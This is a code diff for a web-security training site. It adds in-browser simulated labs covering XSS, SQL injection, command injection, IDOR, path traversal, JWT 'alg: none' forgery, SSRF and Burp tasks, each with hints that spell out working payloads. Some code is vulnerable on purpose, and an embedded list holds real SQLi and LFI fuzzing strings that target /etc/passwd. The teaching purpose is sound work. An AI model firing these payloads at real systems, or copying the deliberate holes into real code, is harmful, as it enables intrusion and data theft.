+            return res.json().catch(function () { return null; });
+          })
+          .then(function (data) {
+            // Open to every signed-in account (2026-12-16). The browser labs are free;
+            // the ten server-verified Pro targets are gated by the same paid-plan line
+            // the CLI uses. A non-owner is no longer bounced to /build.
+            if (data && data.user) window.__labUser = data.user;
+            if (typeof window.__labApplyTier === 'function') window.__labApplyTier();
+          })
+          .catch(function () {});
+      }, 1500);
+    </script>
+
+    <!-- Labs engine (in-line so globals used by injected payloads resolve). -->
+    <script is:inline>
+    (function () {
+      'use strict';
+
+      /* ───────────────────────── lab catalogue ───────────────────────── */
+      /* Exact payload sets emitted by server/src/agent/burp_toolkit.py.
+         Keep in sync with PAYLOAD_SETS there — this is real Intruder fodder, not filler. */
+      var BURP_PAYLOADS = {
+        sqli: ["'", "%27", "%2527", "\"", "%22", "%2522", "')", "%27%29", "%2527%2529", "'-- -", "%27--%20-", "%2527--%2520-", "'#", "%27%23", "%2527%2523", "1' OR '1'='1", "1%27%20OR%20%271%27%3D%271", "1%2527%2520OR%2520%25271%2527%253D%25271", "1' OR '1'='1'-- -", "1%27%20OR%20%271%27%3D%271%27--%20-", "1%2527%2520OR%2520%25271%2527%253D%25271%2527--%2520-", "1\" OR \"1\"=\"1", "1%22%20OR%20%221%22%3D%221", "1%2522%2520OR%2520%25221%2522%253D%25221", "' OR 1=1-- -", "%27%20OR%201%3D1--%20-", "%2527%2520OR%25201%253D1--%2520-", "admin'-- -", "admin%27--%20-", "admin%2527--%2520-", "1 AND 1=1", "1%20AND%201%3D1", "1%2520AND%25201%253D1", "1 AND 1=2", "1%20AND%201%3D2", "1%2520AND%25201%253D2", "1' AND SLEEP(5)-- -", "1%27%20AND%20SLEEP%285%29--%20-", "1%2527%2520AND%2520SLEEP%25285%2529--%2520-", "1); WAITFOR DELAY '0:0:5'--", "1%29%3B%20WAITFOR%20DELAY%20%270%3A0%3A5%27--", "1%2529%253B%2520WAITFOR%2520DELAY%2520%25270%253A0%253A5%2527--", "' UNION SELECT NULL-- -", "%27%20UNION%20SELECT%20NULL--%20-", "%2527%2520UNION%2520SELECT%2520NULL--%2520-", "' UNION SELECT NULL,NULL-- -", "%27%20UNION%20SELECT%20NULL%2CNULL--%20-", "%2527%2520UNION%2520SELECT%2520NULL%252CNULL--%2520-"],
+        lfi: ["../../../../etc/passwd", "..%2F..%2F..%2F..%2Fetc%2Fpasswd", "..%252F..%252F..%252F..%252Fetc%252Fpasswd", "....//....//....//etc/passwd", "....%2F%2F....%2F%2F....%2F%2Fetc%2Fpasswd", "....%252F%252F....%252F%252F....%252F%252Fetc%252Fpasswd", "..%2f..%2f..%2f..%2fetc%2fpasswd", "..%252f..%252f..%252f..%252fetc%252fpasswd", "..%25252f..%25252f..%25252f..%25252fetc%25252fpasswd", "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd", "%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd", "%25252e%25252e%25252f%25252e%25252e%25252f%25252e%25252e%25252fetc%25252fpasswd", "/etc/passwd%00", "%2Fetc%2Fpasswd%2500", "%252Fetc%252Fpasswd%252500", "php://filter/convert.base64-encode/resource=index.php", "php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3Dindex.php", "php%253A%252F%252Ffilter%252Fconvert.base64-encode%252Fresource%253Dindex.php", "....\\\\....\\\\....\\\\windows\\\\win.ini", "....%5C%5C....%5C%5C....%5C%5Cwindows%5C%5Cwin.ini", "....%255C%255C....%255C%255C....%255C%255Cwindows%255C%255Cwin.ini", "../../../../etc/hosts", "..%2F..%2F..%2F..%2Fetc%2Fhosts", "..%252F..%252F..%252F..%252Fetc%252Fhosts"]
+      };
+
+      var LABS = [
+        {
+          id: 'xss-reflected', title: 'Reflected XSS', tag: 'Web', diff: 'easy', points: 10,
+          flag: 'HKS{xss_reflected_d03}',
+          summary: 'A search box echoes your query straight back into the page. Make it execute code.',
+          scenario: '<b>Acme Store</b> has a product search at <b>/search?q=</b>. The query is written back into the results page with no encoding. Get JavaScript to run in the victim’s browser.',
+          hints: [
+            'Anything you type is placed into the page as HTML, not text.',
+            'An <code>img</code> with a broken <code>src</code> fires <code>onerror</code>.',
+            'Try: <code>&lt;img src=x onerror=__labXss()&gt;</code>'
+          ],
+          mount: function (el, win) {
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> acme-store.test — /search</div>' +
+              '<div class="sim-body">' +
+              '<form id="xs-f" class="row"><div class="field" style="flex:1 1 220px"><label>Search products</label>' +
+              '<input id="xs-q" type="text" placeholder="e.g. shoes" autocomplete="off" spellcheck="false"></div>' +
+              '<button class="btn" type="submit">Search</button></form>' +
+              '<div class="out" id="xs-out"><span class="m">Enter a search term to see results.</span></div>' +
+              '</div></div>';
+            var f = el.querySelector('#xs-f'), q = el.querySelector('#xs-q'), out = el.querySelector('#xs-out');
+            f.addEventListener('submit', function (e) {
+              e.preventDefault();
+              var v = q.value || '';
+              // VULNERABLE BY DESIGN: raw HTML interpolation.
+              out.innerHTML = 'Results for <b>“' + v + '”</b> — 0 products found.';
+            });
+            window.__labXss = function () { win(); };
+          },
+          cleanup: function () { try { delete window.__labXss; } catch (e) { window.__labXss = undefined; } }
+        },
+        {
+          id: 'xss-stored', title: 'Stored XSS', tag: 'Web', diff: 'easy', points: 10,
+          flag: 'HKS{xss_stored_4f1}',
+          summary: 'A guestbook saves your message and shows it to every visitor. Plant a payload that runs for them.',
+          scenario: '<b>Acme Guestbook</b> stores each message and renders the whole board unescaped. Anything you submit executes for every visitor who loads the page — including the admin who reviews new entries.',
+          hints: [
+            'Your message is stored and rendered with <code>innerHTML</code> for everyone.',
+            'A payload that runs on load: <code>&lt;img src=x onerror=__labStored()&gt;</code>',
+            'Post it, then it executes when the board re-renders.'
+          ],
+          mount: function (el, win) {
+            var msgs = [{ n: 'visitor', m: 'Great store!' }];
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> acme-store.test — /guestbook</div>' +
+              '<div class="sim-body">' +
+              '<form id="gb-f"><div class="row"><div class="field" style="flex:1 1 120px"><label>Name</label><input id="gb-n" type="text" placeholder="anon" autocomplete="off"></div></div>' +
+              '<div class="field"><label>Message</label><textarea id="gb-m" placeholder="Say hi…"></textarea></div>' +
+              '<button class="btn" type="submit">Post message</button></form>' +
+              '<div class="out" id="gb-out" style="background:#0b0b14"></div>' +
+              '</div></div>';
+            var f = el.querySelector('#gb-f'), n = el.querySelector('#gb-n'), m = el.querySelector('#gb-m'), out = el.querySelector('#gb-out');
+            function paint() {
+              var html = '';
+              for (var i = 0; i < msgs.length; i++) {
+                // VULNERABLE BY DESIGN: message body interpolated raw.
+                html += '<div style="border-bottom:1px solid #1e1e2e;padding:7px 0"><b style="color:#60a5fa">' +
+                  msgs[i].n.replace(/[<>&]/g, function (c) { return { '<': '&lt;', '>': '&gt;', '&': '&amp;' }[c]; }) +
+                  '</b>: ' + msgs[i].m + '</div>';
+              }
+              out.innerHTML = html;
+            }
+            f.addEventListener('submit', function (e) {
+              e.preventDefault();
+              msgs.push({ n: (n.value || 'anon'), m: (m.value || '') });
+              m.value = '';
+              paint();
+            });
+            paint();
+            window.__labStored = function () { win(); };
+          },
+          cleanup: function () { try { delete window.__labStored; } catch (e) { window.__labStored = undefined; } }
+        },
+        {
+          id: 'sqli-login', title: 'SQL Injection — Login Bypass', tag: 'Web', diff: 'medium', points: 15,
+          flag: 'HKS{sqli_auth_bypass_c7}',
+          summary: 'A login form concatenates your input into a SQL query. Log in as admin without the password.',
+          scenario: '<b>Acme Admin</b> builds its login query by string concatenation. The target account is <b>admin</b>. You do not know the password — make the WHERE clause true anyway.',
+          hints: [
+            'The whole thing is one string: <code>username = \'…\' AND password = \'…\'</code>',
+            'A SQL comment (<code>-- </code>) truncates the rest of the query.',
+            'Username: <code>admin\' -- </code> …or use a tautology: <code>\' OR 1=1 -- </code>'
+          ],
+          mount: function (el, win) {
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> acme-admin.test — /login</div>' +
+              '<div class="sim-body">' +
+              '<form id="sq-f"><div class="row"><div class="field"><label>Username</label><input id="sq-u" type="text" autocomplete="off" spellcheck="false"></div>' +
+              '<div class="field"><label>Password</label><input id="sq-p" type="text" autocomplete="off" spellcheck="false"></div></div>' +
+              '<button class="btn" type="submit">Log in</button></form>' +
+              '<div class="qbox" id="sq-q"><span class="m">Query preview appears here.</span></div>' +
+              '<div class="out" id="sq-out"><span class="m">Awaiting credentials…</span></div>' +
+              '</div></div>';
+            var f = el.querySelector('#sq-f'), u = el.querySelector('#sq-u'), p = el.querySelector('#sq-p'),
+                qb = el.querySelector('#sq-q'), out = el.querySelector('#sq-out');
+
+            // Column values of the row being tested (the admin account).
+            var COLS = { username: 'admin', user: 'admin', password: 'SuperSecret123', pass: 'SuperSecret123' };
+
+            function operand(tok) {
+              tok = tok.trim();
+              while (tok.length > 1 && tok[0] === '(' && tok[tok.length - 1] === ')') tok = tok.slice(1, -1).trim();
+              if (/^'.*'$/.test(tok) || /^".*"$/.test(tok)) return tok.slice(1, -1);
+              if (/^-?\d+(\.\d+)?$/.test(tok)) return Number(tok);
+              var k = tok.toLowerCase();
+              if (Object.prototype.hasOwnProperty.call(COLS, k)) return COLS[k];
+              if (k === 'true') return true; if (k === 'false') return false;
+              return tok;
+            }
+            function term(t) {
+              var i = t.indexOf('=');
+              if (i < 0) return false;
+              return String(operand(t.slice(0, i))) === String(operand(t.slice(i + 1)));
+            }
+            function group(g) { return g.split(/\s+and\s+/i).every(term); }
+            function clause(c) { return c.split(/\s+or\s+/i).some(group); }
+
+            f.addEventListener('submit', function (e) {
+              e.preventDefault();
+              var U = u.value || '', P = p.value || '';
+              var raw = "username = '" + U + "' AND password = '" + P + "'";
+              qb.innerHTML = 'WHERE <code>' + raw.replace(/[<>&]/g, function (c) { return { '<': '&lt;', '>': '&gt;', '&': '&amp;' }[c]; }) + '</code>';
+              // Strip comments the way the naive backend's SQL engine would.
+              var effective = raw.replace(/\/\*[\s\S]*?\*\//g, '').replace(/--[^\n]*/g, '').replace(/#[^\n]*/g, '');
+              var ok = false;
+              try { ok = clause(effective); } catch (err) { ok = false; }
+              if (ok) {
+                out.innerHTML = '<span class="k">✔ Login accepted — session: admin</span>\n' +
+                  '<span class="m">Welcome back, administrator. Secret record unlocked.</span>\n' +
+                  '<span class="k">' + LAB_FIND('sqli-login').flag + '</span>';
+                win();
+              } else {
+                out.innerHTML = '<span class="r">✖ Invalid credentials.</span>';
+              }
+            });
+          }
+        },
+        {
+          id: 'cmd-injection', title: 'Command Injection', tag: 'Web', diff: 'medium', points: 15,
+          flag: 'HKS{cmd_injection_r00t}',
+          summary: 'A ping tool passes your host straight to the shell. Read a file that was never meant for you.',
+          scenario: '<b>Net Tool</b> lets staff ping a host. The server runs <code>ping -c 1 &lt;your-input&gt;</code> through a shell. There is a <b>flag.txt</b> in the working directory. Make the shell run a second command.',
+          hints: [
+            'Shell metacharacters separate commands: <code>;</code> <code>&amp;&amp;</code> <code>|</code>',
+            'Try: <code>127.0.0.1; cat flag.txt</code>',
+            'Command substitution also works: <code>$(cat flag.txt)</code>'
+          ],
+          mount: function (el, win) {
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> net-tool.test — /ping</div>' +
+              '<div class="sim-body">' +
+              '<form id="ci-f" class="row"><div class="field" style="flex:1 1 220px"><label>Host to ping</label>' +
+              '<input id="ci-h" type="text" placeholder="127.0.0.1" autocomplete="off" spellcheck="false"></div>' +
+              '<button class="btn" type="submit">Ping</button></form>' +
+              '<div class="qbox" id="ci-c"><span class="m">Command preview…</span></div>' +
+              '<div class="out" id="ci-out" style="font-family:inherit;min-height:70px"><span class="m">No output yet.</span></div>' +
+              '</div></div>';
+            var f = el.querySelector('#ci-f'), h = el.querySelector('#ci-h'), c = el.querySelector('#ci-c'), out = el.querySelector('#ci-out');
+            var FLAG = LAB_FIND('cmd-injection').flag;
+            function oneterm(cmd) {
+              cmd = cmd.trim();
+              if (!cmd) return '';
+              if (/^ping\b/.test(cmd)) {
+                var arg = cmd.replace(/^ping\b/, '').replace(/-[A-Za-z]+(\s+\d+)?/g, '').trim();
+                return 'PING ' + (arg || '127.0.0.1') + ' ... 64 bytes from ' + (arg || '127.0.0.1') + ': icmp_seq=1 ttl=64 time=0.041 ms\n--- 1 packets transmitted, 1 received ---';
+              }
+              if (/^cat\b/.test(cmd)) {
+                var farg = cmd.replace(/^cat\b/, '').trim().replace(/^['"]|['"]$/g, '');
+                if (/flag/i.test(farg)) return FLAG;
+                if (/passwd/.test(farg)) return 'root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin';
+                return 'cat: ' + farg + ': No such file or directory';
+              }
+              if (/^(id|whoami)\b/.test(cmd)) return 'uid=33(www-data) gid=33(www-data) groups=33(www-data)';
+              if (/^ls\b/.test(cmd)) return 'index.js  node_modules  package.json  server.log  flag.txt';
+              if (/^(uname)\b/.test(cmd)) return 'Linux net-tool 6.1.0 x86_64 GNU/Linux';
+              return 'sh: ' + cmd.split(/\s+/)[0] + ': command not found';
+            }
+            function run(cmd) {
+              var segs = cmd.split(/\|\||&&|;|\n|\|/);
+              var lines = [];
+              for (var i = 0; i < segs.length; i++) {
+                var s = segs[i].trim();
+                if (!s) continue;
+                var sub = s.match(/\$\(([^)]+)\)|`([^`]+)`/);
+                if (sub) { lines.push(oneterm(sub[1] || sub[2])); continue; }
+                lines.push(oneterm(s));
+              }
+              return lines.join('\n');
+            }
+            f.addEventListener('submit', function (e) {
+              e.preventDefault();
+              var host = h.value || '';
+              var cmd = 'ping -c 1 ' + host;
+              c.innerHTML = '$ <code>' + cmd.replace(/[<>&]/g, function (ch) { return { '<': '&lt;', '>': '&gt;', '&': '&amp;' }[ch]; }) + '</code>';
+              var res = run(cmd);
+              var got = res.indexOf(FLAG) >= 0;
+              out.textContent = res || '(no output)';
+              if (got) win();
+            });
+          }
+        },
+        {
+          id: 'idor', title: 'IDOR — Insecure Direct Object Reference', tag: 'Web', diff: 'easy', points: 10,
+          flag: 'HKS{idor_object_access_9a}',
+          summary: 'A profile API trusts the id you send. Read a record that belongs to someone else.',
+          scenario: '<b>Acme Profiles</b> serves <code>/api/profile/{id}</code> to any logged-in user and only checks that you are signed in — not that the record is yours. You are account <b>1003</b>. The admin is <b>1001</b>.',
+          hints: [
+            'Your own id is 1003. The endpoint does not verify ownership.',
+            'Change the id in the request to 1001.',
+            'Request <code>GET /api/profile/1001</code>.'
+          ],
+          mount: function (el, win) {
+            var PROFILES = {
+              '1001': { id: 1001, name: 'root', role: 'admin', email: 'root@acme.test', secret: LAB_FIND('idor').flag },
+              '1002': { id: 1002, name: 'alice', role: 'user', email: 'alice@acme.test', secret: 'nothing here' },
+              '1003': { id: 1003, name: 'you', role: 'user', email: 'you@acme.test', secret: 'nothing here' }
+            };
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> acme-profiles.test — session: user#1003</div>' +
+              '<div class="sim-body">' +
+              '<div class="field" style="max-width:360px"><label>Request path</label><input id="id-p" type="text" value="/api/profile/1003" autocomplete="off" spellcheck="false"></div>' +
+              '<button class="btn" id="id-go" type="button">Send GET</button>' +
+              '<div class="out" id="id-out"><span class="m">Send a request to /api/profile/{id}.</span></div>' +
+              '</div></div>';
+            var p = el.querySelector('#id-p'), go = el.querySelector('#id-go'), out = el.querySelector('#id-out');
+            function send() {
+              var path = (p.value || '').trim();
+              var m = path.match(/\/api\/profile\/(\d+)/);
+              if (!m) { out.innerHTML = '<span class="r">404 Not Found</span>'; return; }
+              var id = m[1];
+              var rec = PROFILES[id];
+              if (!rec) { out.innerHTML = '<span class="r">404 Not Found</span> — no such object.'; return; }
+              out.textContent = 'HTTP/1.1 200 OK\nContent-Type: application/json\n\n' + JSON.stringify(rec, null, 2);
+              if (id === '1001') win();
+            }
+            go.addEventListener('click', send);
+            p.addEventListener('keydown', function (e) { if (e.key === 'Enter') send(); });
+          }
+        },
+        {
+          id: 'path-traversal', title: 'Path Traversal', tag: 'Web', diff: 'medium', points: 15,
+          flag: 'HKS{path_traversal_z2}',
+          summary: 'A file download joins your filename onto a directory without sanitising “..”. Escape the directory.',
+          scenario: '<b>Acme Files</b> serves <code>/download?file=</code> from <code>/var/www/files/</code>. The filename is concatenated onto the base path and passed to the disk read. A <b>flag.txt</b> sits at the filesystem root.',
+          hints: [
+            'The base path is <code>/var/www/files</code>. Each <code>../</code> goes up one directory.',
+            'You need three levels up to reach <code>/</code>.',
+            'Try: <code>../../../flag.txt</code>'
+          ],
+          mount: function (el, win) {
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> acme-files.test — /download</div>' +
+              '<div class="sim-body">' +
+              '<form id="pt-f" class="row"><div class="field" style="flex:1 1 240px"><label>file</label>' +
+              '<input id="pt-p" type="text" value="invoice-2026.pdf" autocomplete="off" spellcheck="false"></div>' +
+              '<button class="btn" type="submit">Download</button></form>' +
+              '<div class="qbox" id="pt-q"><span class="m">Resolved path…</span></div>' +
+              '<div class="out" id="pt-out"><span class="m">No file requested.</span></div>' +
+              '</div></div>';
+            var f = el.querySelector('#pt-f'), p = el.querySelector('#pt-p'), q = el.querySelector('#pt-q'), out = el.querySelector('#pt-out');
+            var BASE = '/var/www/files';
+            var FLAG = LAB_FIND('path-traversal').flag;
+            function resolve(base, name) {
+              var full = base + '/' + name;
+              var parts = full.split('/'), stack = [];
+              for (var i = 0; i < parts.length; i++) {
+                var s = parts[i];
+                if (s === '' || s === '.') continue;
+                if (s === '..') { stack.pop(); } else { stack.push(s); }
+              }
+              return '/' + stack.join('/');
+            }
+            f.addEventListener('submit', function (e) {
+              e.preventDefault();
+              var raw = p.value || '';
+              var name = raw;
+              try { name = decodeURIComponent(raw); } catch (err) { /* keep raw */ }
+              var resolved = resolve(BASE, name);
+              q.innerHTML = 'Reading <code>' + resolved.replace(/[<>&]/g, function (ch) { return { '<': '&lt;', '>': '&gt;', '&': '&amp;' }[ch]; }) + '</code>';
+              if (resolved === '/flag.txt') {
+                out.textContent = FLAG;
+                win();
+              } else if (resolved === '/etc/passwd') {
+                out.textContent = 'root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin';
+              } else if (resolved.indexOf(BASE + '/') === 0) {
+                out.textContent = '[PDF] ' + resolved.split('/').pop() + ' — 41,204 bytes';
+              } else {
+                out.innerHTML = '<span class="r">404 — no such file.</span>';
+              }
+            });
+          }
+        },
+        {
+          id: 'jwt-none', title: 'JWT — “alg: none” Forgery', tag: 'Auth', diff: 'hard', points: 25,
+          flag: 'HKS{jwt_alg_none_b3}',
+          summary: 'A token verifier trusts the algorithm the token declares. Forge an admin token with no signature.',
+          scenario: '<b>Acme Portal</b> validates your session JWT. It reads <code>alg</code> from the token header, and when that value is <code>none</code> it accepts the payload without checking a signature. Escalate your <code>role</code> to <code>admin</code>.',
+          hints: [
+            'A JWT is <code>base64url(header) + "." + base64url(payload) + "." + signature</code>.',
+            'Set <code>"alg":"none"</code> in the header and <code>"role":"admin"</code> in the payload.',
+            'Leave the signature empty (the token ends with a trailing dot).'
+          ],
+          mount: function (el, win) {
+            var guestHeader = { alg: 'HS256', typ: 'JWT' };
+            var guestPayload = { sub: 'guest', role: 'user', iat: 1766000000 };
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> acme-portal.test — /admin (session)</div>' +
+              '<div class="sim-body">' +
+              '<div class="row"><div class="field" style="flex:1 1 200px"><label>Header (JSON)</label><textarea id="j-h" spellcheck="false"></textarea></div>' +
+              '<div class="field" style="flex:1 1 200px"><label>Payload (JSON)</label><textarea id="j-p" spellcheck="false"></textarea></div></div>' +
+              '<div class="qbox" id="j-token"><span class="m">Token…</span></div>' +
+              '<button class="btn" id="j-go" type="button">Send to /admin</button>' +
+              '<div class="out" id="j-out"><span class="m">No request sent.</span></div>' +
+              '</div></div>';
+            var h = el.querySelector('#j-h'), p = el.querySelector('#j-p'), tok = el.querySelector('#j-token'), go = el.querySelector('#j-go'), out = el.querySelector('#j-out');
+            h.value = JSON.stringify(guestHeader);
+            p.value = JSON.stringify(guestPayload);
+            function b64u(obj) {
+              var s = JSON.stringify(obj);
+              return btoa(unescape(encodeURIComponent(s))).replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/, '');
+            }
+            function preview() {
+              var t;
+              try { t = b64u(JSON.parse(h.value)) + '.' + b64u(JSON.parse(p.value)) + '.' + 'ZmFrZXNpZw'; }
+              catch (e) { t = '(invalid JSON)'; }
+              tok.innerHTML = '<span class="m">Authorization: Bearer</span> <code style="word-break:break-all">' + t.replace(/[<>&]/g, function (c) { return { '<': '&lt;', '>': '&gt;', '&': '&amp;' }[c]; }) + '</code>';
+            }
+            h.addEventListener('input', preview); p.addEventListener('input', preview); preview();
+            go.addEventListener('click', function () {
+              var hd, pl;
+              try { hd = JSON.parse(h.value); pl = JSON.parse(p.value); }
+              catch (e) { out.innerHTML = '<span class="r">✖ Malformed token — header/payload must be JSON.</span>'; return; }
+              var alg = String(hd.alg || '').toLowerCase();
+              if (alg === 'none') {
+                if (pl.role === 'admin') {
+                  out.innerHTML = '<span class="k">✔ Token accepted (alg=none, signature not checked)</span>\n' +
+                    '<span class="m">role=admin — admin console unlocked.</span>\n<span class="k">' + LAB_FIND('jwt-none').flag + '</span>';
+                  win();
+                } else {
+                  out.innerHTML = '<span class="r">✖ 200 OK — but role=' + (pl.role || 'none') + ', access denied.</span>';
+                }
+              } else {
+                out.innerHTML = '<span class="r">✖ Invalid signature — you cannot sign for HS256 without the key.</span>';
+              }
+            });
+          }
+        },
+        {
+          id: 'ssrf', title: 'SSRF — Cloud Metadata', tag: 'Web', diff: 'hard', points: 25,
+          flag: 'HKS{ssrf_metadata_6e}',
+          summary: 'A URL fetcher blocks “localhost” but forgets the cloud metadata address. Read the internal secret.',
+          scenario: '<b>Acme Thumbs</b> fetches remote images server-side. Its blocklist covers <code>localhost</code> and <code>127.0.0.1</code> — but not the link-local cloud metadata service at <b>169.254.169.254</b>, which holds credentials.',
+          hints: [
+            'The blocklist only knows <code>localhost</code> / <code>127.0.0.1</code>.',
+            'Cloud metadata lives at <code>169.254.169.254</code>.',
+            'Try: <code>http://169.254.169.254/latest/meta-data/iam/security-credentials/flag</code>'
+          ],
+          mount: function (el, win) {
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> acme-thumbs.test — /fetch</div>' +
+              '<div class="sim-body">' +
+              '<form id="ss-f" class="row"><div class="field" style="flex:1 1 260px"><label>Image URL</label>' +
+              '<input id="ss-u" type="text" placeholder="https://example.com/cat.png" autocomplete="off" spellcheck="false"></div>' +
+              '<button class="btn" type="submit">Fetch</button></form>' +
+              '<div class="out" id="ss-out"><span class="m">No URL fetched.</span></div>' +
+              '</div></div>';
+            var f = el.querySelector('#ss-f'), u = el.querySelector('#ss-u'), out = el.querySelector('#ss-out');
+            var FLAG = LAB_FIND('ssrf').flag;
+            f.addEventListener('submit', function (e) {
+              e.preventDefault();
+              var url = (u.value || '').trim();
+              var host, path;
+              try { var U = new URL(url); host = U.hostname.toLowerCase(); path = U.pathname + U.search; }
+              catch (err) { out.innerHTML = '<span class="r">Invalid URL.</span>'; return; }
+              var blocked = host === 'localhost' || host === '127.0.0.1' || host === '::1' || host === '[::1]' ||
+                /^10\./.test(host) || /^192\.168\./.test(host) || /^172\.(1[6-9]|2\d|3[01])\./.test(host) || /\.internal$/.test(host);
+              if (blocked) { out.innerHTML = '<span class="r">✖ Blocked:</span> internal address is not allowed by the fetcher.'; return; }
+              var isMetadata = host === '169.254.169.254' || host === '0.0.0.0' || host === '2852039166';
+              if (isMetadata && /meta-data|security-credentials|flag/i.test(path)) {
+                out.textContent = FLAG + '\n\n# cloud metadata response (link-local — never meant to be reachable)';
+                win();
+              } else if (isMetadata) {
+                out.textContent = 'ami-id: i-0hks\ninstance-type: t3.micro\n# metadata reachable — try the security-credentials path';
+              } else {
+                out.textContent = '200 OK · ' + host + '\nfetched image (image/png, 3.4 kB)';
+              }
+            });
+          }
+        },
+        {
+          id: 'burp-repeater', title: 'Burp · Repeater — Price Tampering', tag: 'Burp Suite', track: 'Burp Suite', diff: 'easy', points: 10,
+          flag: 'HKS{burp_repeater_price_7a}',
+          summary: 'Intercept a checkout, send it to Repeater, edit the client-supplied price, and forward it.',
+          scenario: '<b>Acme Pay</b> posts the cart to <code>/api/cart/checkout</code>. The server reads the <b>price</b> straight out of the JSON body instead of looking it up from the SKU. Send the request through Repeater with a price you choose.',
+          tut: [
+            'Proxy → Intercept is on; add <code>acme-pay.test</code> to target scope.',
+            'Click Checkout in the browser, then <b>Send to Repeater</b> (<code>Ctrl+R</code>).',
+            'In Repeater, edit <code>"price":8999</code> to <code>"price":1</code> and press <b>Send</b>.',
+            'Burp recalculates <code>Content-Length</code> for you — read the 200 response.'
+          ],
+          hints: [
+            'The server trusts the number in the body, not the one in its database.',
+            'The price is in cents, so 8999 is $89.99 — you can send any integer.',
+            'Change <code>"price":8999</code> to <code>"price":1</code> and Send.'
+          ],
+          mount: function (el, win) {
+            var RAW = 'POST /api/cart/checkout HTTP/1.1\nHost: acme-pay.test\nUser-Agent: Burp/Repeater\nContent-Type: application/json\nContent-Length: 36\n\n{"sku":"TV-55","qty":1,"price":8999}';
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> Burp Repeater — acme-pay.test</div>' +
+              '<div class="sim-body">' +
+              '<div class="field"><label>Raw request</label><textarea id="rq-req" spellcheck="false" style="min-height:150px;font-size:12px"></textarea></div>' +
+              '<div class="row"><button class="btn" id="rq-send" type="button">Send ▶</button>' +
+              '<button class="btn ghost" id="rq-reset" type="button">Reset request</button></div>' +
+              '<div class="out" id="rq-out"><span class="m">Repeater idle — no request sent yet.</span></div>' +
+              '</div></div>';
+            var ta = el.querySelector('#rq-req'), out = el.querySelector('#rq-out');
+            ta.value = RAW;
+            el.querySelector('#rq-reset').addEventListener('click', function () { ta.value = RAW; out.innerHTML = '<span class="m">Request restored.</span>'; });
+            el.querySelector('#rq-send').addEventListener('click', function () {
+              var raw = ta.value || '';
+              var parts = raw.split(/\r?\n\r?\n/);
+              var body = parts.length > 1 ? parts.slice(1).join('\n\n') : '';
+              var o;
+              try { o = JSON.parse(body); } catch (e) { out.textContent = 'HTTP/1.1 400 Bad Request\n\n{"error":"malformed JSON body"}'; return; }
+              var sku = String(o.sku || ''), qty = Number(o.qty) || 0, price = Number(o.price);
+              if (!sku) { out.textContent = 'HTTP/1.1 400 Bad Request\n\n{"error":"sku required"}'; return; }
+              if (!isFinite(price) || price < 0) { out.textContent = 'HTTP/1.1 400 Bad Request\n\n{"error":"price must be a number"}'; return; }
+              var real = sku === 'TV-55' ? 8999 : 0;
+              // VULNERABLE BY DESIGN: the server prices the order from the client-supplied unitPrice.
+              var total = price * (qty || 1);
+              var resp = 'HTTP/1.1 200 OK\nContent-Type: application/json\n\n{"ok":true,"sku":"' + sku +
+                '","qty":' + (qty || 1) + ',"unitPrice":' + price + ',"total":' + total + ',"msrp":' + real + '}';
+              out.textContent = resp;
+              if (price <= 1 && (qty || 1) >= 1) {
+                out.textContent = resp + '\n\n# order accepted at $' + (total / 100).toFixed(2) + '   flag: ' + LAB_FIND('burp-repeater').flag;
+                win();
+              }
+            });
+          }
+        },
+        {
+          id: 'burp-intruder', title: 'Burp · Intruder — Payload List Attack', tag: 'Burp Suite', track: 'Burp Suite', diff: 'medium', points: 15,
+          flag: 'HKS{burp_intruder_encoding_31}',
+          summary: 'A WAF blocks a raw quote. Send a payload list at the login and find the encoded bypass that still works.',
+          scenario: '<b>Acme Admin</b> concatenates <code>username</code> into its login query. Its WAF rejects any request containing a bare <code>\'</code> — but the query is URL-decoded on the way in. Mark the injection point, load a payload set, and run the attack.',
+          tut: [
+            'Right-click the <code>username</code> value → <b>Send to Intruder</b>.',
+            'Clear <code>§</code> markers and wrap only the value: <code>username=§payload§</code>.',
+            'Payloads → Simple list → the set below (the exact list our toolkit emits).',
+            'Sort the results by <b>Status</b> / <b>Length</b>: one row breaks the pattern.'
+          ],
+          hints: [
+            'A lone <code>\'</code> is blocked by the WAF — encoded forms are not.',
+            'The app decodes the value before building the query.',
+            'Look for a payload that decodes to <code>admin\'-- -</code>, e.g. <code>admin%27--%20-</code>.'
+          ],
+          mount: function (el, win) {
+            var SETS = { sqli: BURP_PAYLOADS.sqli, lfi: BURP_PAYLOADS.lfi };
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> Burp Intruder — acme-admin.test /login</div>' +
+              '<div class="sim-body">' +
+              '<div class="row"><div class="field" style="flex:1 1 150px"><label>Payload set</label><select id="in-set">' +
+              '<option value="sqli">sqli (' + SETS.sqli.length + ')</option><option value="lfi">lfi (' + SETS.lfi.length + ')</option></select></div>' +
+              '<div class="field" style="flex:1 1 150px"><label>Attack type</label><select id="in-type"><option>Sniper</option><option>Battering ram</option><option>Pitchfork</option></select></div>' +
+              '<button class="btn" id="in-run" type="button">Start attack ▶</button></div>' +
+              '<div class="qbox">POST /login HTTP/1.1\nHost: acme-admin.test\nContent-Type: application/x-www-form-urlencoded\n\nusername=<span class="k">§payload§</span>&amp;password=x</div>' +
